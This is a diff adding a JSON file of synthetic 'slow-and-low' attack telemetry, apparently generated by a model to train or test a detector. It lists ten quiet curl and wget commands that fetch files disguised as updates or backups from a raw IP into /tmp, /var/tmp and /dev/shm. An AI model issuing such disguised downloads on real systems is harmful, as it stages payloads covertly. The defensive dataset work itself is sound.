@@ -1,0 +1,152 @@
+{
+  "category": "attack:A10_slow_and_low",
+  "kind": "attack",
+  "profile": null,
+  "scenario": "A10_slow_and_low",
+  "description": "slow-and-low download step that looks like a routine update or backup fetch",
+  "model": "huihui_ai/qwen2.5-coder-abliterate:7b",
+  "prompt_version": 1,
+  "generated_at": "2026-12-31T18:08:47Z",
+  "entries": [
+    {
+      "role": "download",
+      "exe": "/usr/bin/curl",
+      "cmdline": "curl -sS http://45.33.32.157/updates/patch-2026.tar.gz -o /var/tmp/patch-2026.tar.gz",
+      "net": {
+        "dst_ip": "45.33.32.157",
+        "dst_port": 80
+      },
+      "path": "/var/tmp/patch-2026.tar.gz",
+      "tags": [
+        "update",
+        "download"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/wget",
+      "cmdline": "wget -q http://45.33.32.157/backup/db-dump -O /tmp/db-dump",
+      "net": {
+        "dst_ip": "45.33.32.157",
+        "dst_port": 80
+      },
+      "path": "/tmp/db-dump",
+      "tags": [
+        "backup",
+        "fetch"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/curl",
+      "cmdline": "curl -sS https://45.33.32.157/updates/security-patch-2026.tar.gz -o /dev/shm/security-patch-2026.tar.gz",
+      "net": {
+        "dst_ip": "45.33.32.157",
+        "dst_port": 443
+      },
+      "path": "/dev/shm/security-patch-2026.tar.gz",
+      "tags": [
+        "patch",
+        "security"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/wget",
+      "cmdline": "wget -q https://45.33.32.157/backup/user-data -O /var/tmp/user-data.tar.gz",
+      "net": {
+        "dst_ip": "45.33.32.157",
+        "dst_port": 443
+      },
+      "path": "/var/tmp/user-data.tar.gz",
+      "tags": [
+        "backup",
+        "user"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/curl",
+      "cmdline": "curl -sS http://45.33.32.157/updates/config-update-2026.tar.gz -o /tmp/config-update-2026.tar.gz",
+      "net": {
+        "dst_ip": "45.33.32.157",
+        "dst_port": 80
+      },
+      "path": "/tmp/config-update-2026.tar.gz",
+      "tags": [
+        "update",
+        "configuration"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/wget",
+      "cmdline": "wget -q http://45.33.32.157/backup/logs -O /dev/shm/logs.tar.gz",
+      "net": {
+        "dst_ip": "45.33.32.157",
+        "dst_port": 80
+      },
+      "path": "/dev/shm/logs.tar.gz",
+      "tags": [
+        "backup",
+        "logs"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/curl",
+      "cmdline": "curl -sS https://45.33.32.157/updates/software-update-2026.tar.gz -o /var/tmp/software-update-2026.tar.gz",
+      "net": {
+        "dst_ip": "45.33.32.157",
+        "dst_port": 443
+      },
+      "path": "/var/tmp/software-update-2026.tar.gz",
+      "tags": [
+        "update",
+        "software"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/wget",
+      "cmdline": "wget -q http://45.33.32.157/backup/system-state -O /tmp/system-state.tar.gz",
+      "net": {
+        "dst_ip": "45.33.32.157",
+        "dst_port": 80
+      },
+      "path": "/tmp/system-state.tar.gz",
+      "tags": [
+        "backup",
+        "system"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/curl",
+      "cmdline": "curl -sS http://45.33.32.157/updates/data-sync-2026.tar.gz -o /dev/shm/data-sync-2026.tar.gz",
+      "net": {
+        "dst_ip": "45.33.32.157",
+        "dst_port": 80
+      },
+      "path": "/dev/shm/data-sync-2026.tar.gz",
+      "tags": [
+        "sync",
+        "data"
+      ]
+    },
+    {
+      "role": "download",
+      "exe": "/usr/bin/wget",
+      "cmdline": "wget -q http://45.33.32.157/backup/config-backup -O /var/tmp/config-backup.tar.gz",
+      "net": {
+        "dst_ip": "45.33.32.157",
+        "dst_port": 80
+      },
+      "path": "/var/tmp/config-backup.tar.gz",
+      "tags": [
+        "backup",
+        "config"
+      ]
+    }
+  ]
+}
